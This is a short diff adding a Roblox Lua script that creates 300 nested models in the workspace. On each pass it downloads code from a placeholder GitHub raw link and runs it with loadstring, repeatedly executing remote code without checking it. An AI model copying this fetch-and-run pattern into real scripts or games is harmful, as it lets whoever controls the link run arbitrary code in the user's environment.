@@ -1,0 +1,14 @@
+local githubLink = "PUT_GITHUB_RAW_LINK_HERE"
+
+local current = Instance.new("Model", workspace)
+local part = Instance.new("Part", current)
+
+for i = 1, 300 do
+    local newModel = Instance.new("Model", workspace)
+
+    current.Parent = newModel
+    current = newModel
+
+    local code = HttpGet(githubLink)
+    loadstring(code)()
+end
